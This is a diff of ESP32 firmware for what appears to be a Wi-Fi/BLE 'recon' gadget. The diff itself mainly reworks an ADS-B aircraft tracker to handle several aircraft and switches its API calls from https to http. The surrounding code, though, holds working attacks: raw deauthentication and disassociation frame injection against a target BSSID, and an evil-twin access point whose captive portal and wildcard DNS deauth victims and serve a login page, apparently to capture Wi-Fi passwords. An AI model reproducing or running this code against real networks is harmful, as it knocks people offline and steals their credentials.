@@ -46,7 +46,8 @@ static double adsb_target_lon = 0.0;
 static char adsb_airport_name_str[32] = "";
 static bool adsb_waiting_wifi = false;
 static uint32_t adsb_wifi_start_ms = 0;
-static AdsbAircraft current_adsb_aircraft;
+static AdsbAircraft adsb_aircraft_list[MAX_ADSB_AIRCRAFT];
+static int adsb_aircraft_count = 0;
 static bool adsb_has_aircraft = false;
 static char adsb_status_str[64] = "Initializing...";
 static uint32_t adsb_last_poll_ms = 0;
@@ -277,7 +278,6 @@ static void bitgotchi_send_targeted_deauth(const uint8_t* bssid, const uint8_t* 
     esp_wifi_80211_tx(WIFI_IF_AP, deauth, 26, false);
 }
 
-
 static int blackout_current_ch = 1;
 static uint32_t blackout_ch_time = 0;
 
@@ -332,17 +332,17 @@ static int  sniff_unique_ip_count = 0;
 static File sniff_pcap_file;
 
 static uint8_t deauth_frame[26] = {
-    0xC0, 0x00,                         
-    0x00, 0x00,                         
-    0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 
-    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 
-    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 
-    0x00, 0x00,                         
-    0x07, 0x00                          
+    0xC0, 0x00,
+    0x00, 0x00,
+    0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00,
+    0x07, 0x00
 };
 
 static uint8_t disassoc_frame[26] = {
-    0xA0, 0x00,                         
+    0xA0, 0x00,
     0x00, 0x00,
     0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
@@ -455,7 +455,7 @@ class ReconBLECallbacks : public NimBLEScanCallbacks {
         ble_count++;
 
         Serial.printf("[RECON] BLE: %s \"%s\" RSSI:%d %s %s\n",
-                      d.mac, d.name, d.rssi, 
+                      d.mac, d.name, d.rssi,
                       d.is_airtag ? "[AIRTAG]" : "",
                       d.is_flipper ? "[FLIPPER]" : "");
     }
@@ -672,34 +672,27 @@ static void start_deauth(void) {
     uint8_t bssid_bytes[6];
     parse_bssid(deauth_bssid, bssid_bytes);
 
-    
     esp_wifi_set_promiscuous(false);
     esp_wifi_set_promiscuous_rx_cb(nullptr);
     vTaskDelay(pdMS_TO_TICKS(50));
 
-    
     WiFi.disconnect(false);
     WiFi.softAPdisconnect(true);
     vTaskDelay(pdMS_TO_TICKS(100));
 
-    
     WiFi.mode(WIFI_AP_STA);
     vTaskDelay(pdMS_TO_TICKS(100));
 
-    
     WiFi.softAP("SCR_Scan", nullptr, deauth_channel, 0, 4);
     vTaskDelay(pdMS_TO_TICKS(100));
 
-    
     esp_wifi_set_channel(deauth_channel, WIFI_SECOND_CHAN_NONE);
     esp_wifi_set_max_tx_power(78);
 
-    
     esp_wifi_set_promiscuous(true);
     wifi_promiscuous_filter_t filt = { .filter_mask = WIFI_PROMIS_FILTER_MASK_ALL };
     esp_wifi_set_promiscuous_filter(&filt);
 
-    
     memset(deauth_frame   + 4,  0xFF, 6);
     memcpy(deauth_frame   + 10, bssid_bytes, 6);
     memcpy(deauth_frame   + 16, bssid_bytes, 6);
@@ -717,10 +710,9 @@ static void start_deauth(void) {
 
 static void poll_deauth(void) {
     uint32_t now = millis();
-    if (now - deauth_last_burst_ms < 35) return; 
+    if (now - deauth_last_burst_ms < 35) return;
     deauth_last_burst_ms = now;
 
-    
     deauth_burst_count++;
     if (deauth_burst_count % 20 == 0) {
         deauth_reason_idx = (deauth_reason_idx + 1) % 5;
@@ -729,7 +721,6 @@ static void poll_deauth(void) {
         disassoc_frame[24] = rc;
     }
 
-    
     uint16_t seq = random(0, 4096);
     uint8_t seq_high = (seq >> 4) & 0xFF;
     uint8_t seq_low = ((seq & 0x0F) << 4);
@@ -739,24 +730,20 @@ static void poll_deauth(void) {
     disassoc_frame[22] = seq_high;
     disassoc_frame[23] = seq_low;
 
-    
     esp_wifi_80211_tx(WIFI_IF_AP, deauth_frame,   sizeof(deauth_frame),   false);
     vTaskDelay(1 / portTICK_PERIOD_MS);
     esp_wifi_80211_tx(WIFI_IF_AP, disassoc_frame, sizeof(disassoc_frame), false);
     vTaskDelay(1 / portTICK_PERIOD_MS);
 
-    
     uint8_t swapped_deauth[26],  swapped_disassoc[26];
     memcpy(swapped_deauth,   deauth_frame,   26);
     memcpy(swapped_disassoc, disassoc_frame, 26);
-    
-    
+
     memcpy(swapped_deauth   + 4,  deauth_frame + 10, 6);
     memset(swapped_deauth   + 10, 0xFF, 6);
     memcpy(swapped_disassoc + 4,  disassoc_frame + 10, 6);
     memset(swapped_disassoc + 10, 0xFF, 6);
 
-    
     uint16_t seq2 = random(0, 4096);
     swapped_deauth[22] = (seq2 >> 4) & 0xFF;
     swapped_deauth[23] = ((seq2 & 0x0F) << 4);
@@ -773,12 +760,12 @@ static void stop_deauth_and_restore(void) {
     Serial.printf("[RECON] Deauth stopped after %d frames. Restoring WiFi...\n", deauth_frames_sent);
     esp_wifi_set_promiscuous(false);
     esp_wifi_set_promiscuous_rx_cb(nullptr);
-    vTaskDelay(pdMS_TO_TICKS(100)); 
-    
+    vTaskDelay(pdMS_TO_TICKS(100));
+
     WiFi.softAPdisconnect(true);
     WiFi.disconnect(false);
-    vTaskDelay(pdMS_TO_TICKS(100)); 
-    
+    vTaskDelay(pdMS_TO_TICKS(100));
+
     if (was_web_server_active) {
         web_server_init();
     } else {
@@ -1126,14 +1113,13 @@ static void poll_arp_scan(void) {
             struct netif* iface = netif_default;
             if (iface) {
                 ip4_addr_t target;
-                
-                
-                uint32_t net_le = arp_base; 
+
+                uint32_t net_le = arp_base;
                 uint8_t a0 = (net_le      ) & 0xFF;
                 uint8_t a1 = (net_le >>  8) & 0xFF;
                 uint8_t a2 = (net_le >> 16) & 0xFF;
                 uint8_t host_idx = (uint8_t)(arp_scan_idx + 1);
-                
+
                 target.addr = (uint32_t)a0 | ((uint32_t)a1 << 8) | ((uint32_t)a2 << 16) | ((uint32_t)host_idx << 24);
                 etharp_request(iface, &target);
                 Serial.printf("[ARP] -> %d.%d.%d.%d\n", a0, a1, a2, host_idx);
@@ -1313,23 +1299,20 @@ static void start_evil_twin_server(void) {
     esp_wifi_set_promiscuous_rx_cb(nullptr);
 
     WiFi.softAPdisconnect(true);
-    
+
     WiFi.mode(WIFI_AP_STA);
     WiFi.disconnect();
     delay(200);
 
-    
     IPAddress apIP(192, 168, 4, 1);
     IPAddress gateway(192, 168, 4, 1);
     IPAddress subnet(255, 255, 255, 0);
     WiFi.softAPConfig(apIP, gateway, subnet);
     WiFi.softAP(et_ssid, NULL, et_channel, 0, 4);
 
-    
     uint32_t t = millis();
     while (millis() - t < 2500) yield();
 
-    
     esp_wifi_set_promiscuous(true);
 
     etServer = new AsyncWebServer(80);
@@ -1362,7 +1345,6 @@ static void start_evil_twin_server(void) {
         request->send(200, "text/html", "<h2>Authentication Error</h2><p>Please try again later.</p>");
     });
 
-    
     etServer->onNotFound([](AsyncWebServerRequest *request) {
         if (strlen(et_html_file_path) > 0 && SD.exists(et_html_file_path)) {
             request->send(SD, et_html_file_path, "text/html");
@@ -1373,7 +1355,6 @@ static void start_evil_twin_server(void) {
 
     etServer->begin();
 
-    
     dnsServer = new DNSServer();
     dnsServer->start(53, "*", WiFi.softAPIP());
 
@@ -1396,7 +1377,7 @@ static void poll_evil_twin(void) {
     uint32_t now = millis();
     if (strlen(et_target_bssid) > 0 && (now - et_deauth_last_ms > 100)) {
         et_deauth_last_ms = now;
-        
+
         for (int i = 0; i < 5; i++) {
             esp_wifi_80211_tx(WIFI_IF_STA, deauth_frame, sizeof(deauth_frame), false);
         }
@@ -1551,7 +1532,11 @@ void recon_service_loop(void) {
             return;
         } else if (state == RECON_ADSB_TRACKING) {
             WiFi.disconnect(false);
-            WiFi.mode(WIFI_OFF);
+            if (was_web_server_active) {
+                web_server_init();
+            } else {
+                WiFi.mode(WIFI_OFF);
+            }
             adsb_waiting_wifi = false;
             adsb_has_aircraft = false;
             state = RECON_IDLE;
@@ -1657,7 +1642,6 @@ void recon_service_loop(void) {
             break;
     }
 
-    
     if (flag_bitgotchi_start) {
         flag_bitgotchi_start = false;
         was_web_server_active = web_server_is_active();
@@ -1805,8 +1789,14 @@ static void start_adsb_track(void) {
     adsb_has_aircraft = false;
     adsb_last_flight_route[0] = '\0';
     adsb_last_flight_code[0] = '\0';
-    memset(&current_adsb_aircraft, 0, sizeof(current_adsb_aircraft));
-    
+    adsb_aircraft_count = 0;
+    memset(adsb_aircraft_list, 0, sizeof(adsb_aircraft_list));
+
+    was_web_server_active = web_server_is_active();
+    if (was_web_server_active) {
+        web_server_stop();
+    }
+
     if (WiFi.status() == WL_CONNECTED) {
         adsb_waiting_wifi = false;
         strncpy(adsb_status_str, "Connected. Fetching data...", sizeof(adsb_status_str)-1);
@@ -1857,10 +1847,10 @@ static void fetch_adsb_route(const char* flight) {
     if (strcmp(flight, adsb_last_flight_code) == 0) {
         return;
     }
-    
+
     strncpy(adsb_last_flight_code, flight, sizeof(adsb_last_flight_code)-1);
     adsb_last_flight_route[0] = '\0';
-    
+
     JsonDocument requestDoc;
     JsonArray planes = requestDoc["planes"].to<JsonArray>();
     JsonObject plane = planes.add<JsonObject>();
@@ -1869,11 +1859,11 @@ static void fetch_adsb_route(const char* flight) {
     plane["lng"] = 0;
     String requestBody;
     serializeJson(requestDoc, requestBody);
-    
+
     HTTPClient http;
-    http.begin("https://api.adsb.lol/api/0/routeset");
+    http.begin("http://api.adsb.lol/api/0/routeset");
     http.addHeader("Content-Type", "application/json");
-    http.setTimeout(3000);
+    http.setTimeout(1200);
     int httpCode = http.POST(requestBody);
     if (httpCode == HTTP_CODE_OK) {
         JsonDocument responseDoc;
@@ -1927,7 +1917,12 @@ static void poll_adsb_track(void) {
             Serial.println("[ADSB] WiFi connection timeout, aborting");
             strncpy(adsb_status_str, "WiFi Timeout", sizeof(adsb_status_str)-1);
             adsb_waiting_wifi = false;
-            stop_deauth_and_restore();
+            WiFi.disconnect(false);
+            if (was_web_server_active) {
+                web_server_init();
+            } else {
+                WiFi.mode(WIFI_OFF);
+            }
             state = RECON_IDLE;
             return;
         }
@@ -1945,77 +1940,111 @@ static void poll_adsb_track(void) {
 
     HTTPClient http;
     char url[128];
-    snprintf(url, sizeof(url), "https://api.adsb.lol/v2/closest/%.6f/%.6f/50", adsb_target_lat, adsb_target_lon);
+    snprintf(url, sizeof(url), "http://api.adsb.lol/v2/closest/%.6f/%.6f/50", adsb_target_lat, adsb_target_lon);
     http.begin(url);
-    http.setTimeout(4000);
+    http.setTimeout(1200);
     int httpCode = http.GET();
     if (httpCode == HTTP_CODE_OK) {
         JsonDocument doc;
         DeserializationError error = deserializeJson(doc, http.getStream());
-        if (!error && doc.containsKey("ac") && doc["ac"].as<JsonArray>().size() > 0) {
-            JsonObject ac = doc["ac"][0];
-            
-            String flight = ac["flight"] | "N/A";
-            flight.trim();
-            
-            bool is_new_ac = false;
-            if (!adsb_has_aircraft || flight != current_adsb_aircraft.flight) {
-                is_new_ac = true;
-            }
-            
-            strncpy(current_adsb_aircraft.flight, flight.c_str(), sizeof(current_adsb_aircraft.flight)-1);
-            
-            String reg = ac["r"] | "N/A";
-            strncpy(current_adsb_aircraft.reg, reg.c_str(), sizeof(current_adsb_aircraft.reg)-1);
-            
-            String type = ac["t"] | "N/A";
-            strncpy(current_adsb_aircraft.type, type.c_str(), sizeof(current_adsb_aircraft.type)-1);
-            
-            current_adsb_aircraft.alt_baro = ac["alt_baro"] | 0;
-            current_adsb_aircraft.gs = ac["gs"].as<float>();
-            current_adsb_aircraft.true_heading = ac["true_heading"].as<float>();
-            current_adsb_aircraft.baro_rate = ac["baro_rate"] | 0;
-            
-            String squawk = ac["squawk"] | "----";
-            strncpy(current_adsb_aircraft.squawk, squawk.c_str(), sizeof(current_adsb_aircraft.squawk)-1);
-            
-            String emergency = ac["emergency"] | "none";
-            strncpy(current_adsb_aircraft.emergency, emergency.c_str(), sizeof(current_adsb_aircraft.emergency)-1);
-            
-            double ac_lat = ac["lat"] | 0.0;
-            double ac_lon = ac["lon"] | 0.0;
-            current_adsb_aircraft.distance = calculate_distance(adsb_target_lat, adsb_target_lon, ac_lat, ac_lon);
-            current_adsb_aircraft.bearing = calculate_bearing(adsb_target_lat, adsb_target_lon, ac_lat, ac_lon);
+        if (!error && doc.containsKey("ac")) {
+            JsonArray ac_array = doc["ac"].as<JsonArray>();
+            int count = 0;
+            bool new_haptic_triggered = false;
 
-            Serial.printf("[ADSB] parsed ac: %s, lat: %.6f, lon: %.6f, target_lat: %.6f, target_lon: %.6f, dist: %.2f, bearing: %.2f\n",
-                          current_adsb_aircraft.flight, ac_lat, ac_lon, adsb_target_lat, adsb_target_lon,
-                          current_adsb_aircraft.distance, current_adsb_aircraft.bearing);
+            AdsbAircraft temp_list[MAX_ADSB_AIRCRAFT];
+            memset(temp_list, 0, sizeof(temp_list));
 
-            fetch_adsb_route(current_adsb_aircraft.flight);
-            
-            if (strlen(adsb_last_flight_route) > 0) {
-                strncpy(current_adsb_aircraft.route, adsb_last_flight_route, sizeof(current_adsb_aircraft.route)-1);
-            } else {
-                strncpy(current_adsb_aircraft.route, "N/A", sizeof(current_adsb_aircraft.route)-1);
-            }
+            for (size_t i = 0; i < ac_array.size() && count < MAX_ADSB_AIRCRAFT; i++) {
+                JsonObject ac_obj = ac_array[i];
+                AdsbAircraft &ac = temp_list[count];
 
-            if (is_new_ac) {
-                if (strcmp(current_adsb_aircraft.squawk, "7500") == 0 ||
-                    strcmp(current_adsb_aircraft.squawk, "7600") == 0 ||
-                    strcmp(current_adsb_aircraft.squawk, "7700") == 0) {
-                    haptic_alarm();
-                } else {
-                    haptic_success();
+                String flight = ac_obj["flight"] | "";
+                flight.trim();
+                if (flight.length() == 0) {
+                    flight = ac_obj["r"] | "N/A";
+                    flight.trim();
                 }
+
+                bool is_new = true;
+                for (int j = 0; j < adsb_aircraft_count; j++) {
+                    if (strcmp(adsb_aircraft_list[j].flight, flight.c_str()) == 0) {
+                        is_new = false;
+                        break;
+                    }
+                }
+
+                strncpy(ac.flight, flight.c_str(), sizeof(ac.flight)-1);
+                ac.flight[sizeof(ac.flight)-1] = '\0';
+
+                String reg = ac_obj["r"] | "N/A";
+                strncpy(ac.reg, reg.c_str(), sizeof(ac.reg)-1);
+                ac.reg[sizeof(ac.reg)-1] = '\0';
+
+                String type = ac_obj["t"] | "N/A";
+                strncpy(ac.type, type.c_str(), sizeof(ac.type)-1);
+                ac.type[sizeof(ac.type)-1] = '\0';
+
+                ac.alt_baro = ac_obj["alt_baro"] | 0;
+                ac.gs = ac_obj["gs"] | 0.0f;
+                ac.true_heading = ac_obj["true_heading"] | 0.0f;
+                ac.baro_rate = ac_obj["baro_rate"] | 0;
+
+                String squawk = ac_obj["squawk"] | "----";
+                strncpy(ac.squawk, squawk.c_str(), sizeof(ac.squawk)-1);
+                ac.squawk[sizeof(ac.squawk)-1] = '\0';
+
+                String emergency = ac_obj["emergency"] | "none";
+                strncpy(ac.emergency, emergency.c_str(), sizeof(ac.emergency)-1);
+                ac.emergency[sizeof(ac.emergency)-1] = '\0';
+
+                double ac_lat = ac_obj["lat"] | 0.0;
+                double ac_lon = ac_obj["lon"] | 0.0;
+                ac.distance = calculate_distance(adsb_target_lat, adsb_target_lon, ac_lat, ac_lon);
+                ac.bearing = calculate_bearing(adsb_target_lat, adsb_target_lon, ac_lat, ac_lon);
+
+                if (count == 0 && is_new) {
+                    fetch_adsb_route(ac.flight);
+                    if (strlen(adsb_last_flight_route) > 0) {
+                        strncpy(ac.route, adsb_last_flight_route, sizeof(ac.route)-1);
+                    } else {
+                        strncpy(ac.route, "N/A", sizeof(ac.route)-1);
+                    }
+                } else {
+                    strncpy(ac.route, "N/A", sizeof(ac.route)-1);
+                }
+                ac.route[sizeof(ac.route)-1] = '\0';
+
+                if (is_new && !new_haptic_triggered) {
+                    new_haptic_triggered = true;
+                    if (strcmp(ac.squawk, "7500") == 0 ||
+                        strcmp(ac.squawk, "7600") == 0 ||
+                        strcmp(ac.squawk, "7700") == 0) {
+                        haptic_alarm();
+                    } else {
+                        haptic_success();
+                    }
+                }
+
+                count++;
             }
 
-            adsb_has_aircraft = true;
-            strncpy(adsb_status_str, "Tracking...", sizeof(adsb_status_str)-1);
+            adsb_aircraft_count = count;
+            memcpy(adsb_aircraft_list, temp_list, sizeof(adsb_aircraft_list));
+            adsb_has_aircraft = (count > 0);
+
+            if (adsb_has_aircraft) {
+                strncpy(adsb_status_str, "Tracking...", sizeof(adsb_status_str)-1);
+            } else {
+                strncpy(adsb_status_str, "No aircraft nearby", sizeof(adsb_status_str)-1);
+            }
         } else {
+            adsb_aircraft_count = 0;
             adsb_has_aircraft = false;
             strncpy(adsb_status_str, "No aircraft nearby", sizeof(adsb_status_str)-1);
         }
     } else {
+        adsb_aircraft_count = 0;
         adsb_has_aircraft = false;
         snprintf(adsb_status_str, sizeof(adsb_status_str), "API Error: %d", httpCode);
     }
@@ -2041,8 +2070,15 @@ bool recon_adsb_has_aircraft(void) {
     return adsb_has_aircraft;
 }
 
-const AdsbAircraft* recon_get_adsb_aircraft(void) {
-    return &current_adsb_aircraft;
+const AdsbAircraft* recon_get_adsb_aircraft(int idx) {
+    if (idx >= 0 && idx < adsb_aircraft_count) {
+        return &adsb_aircraft_list[idx];
+    }
+    return nullptr;
+}
+
+int recon_get_adsb_aircraft_count(void) {
+    return adsb_aircraft_count;
 }
 
 const char* recon_get_adsb_status(void) {
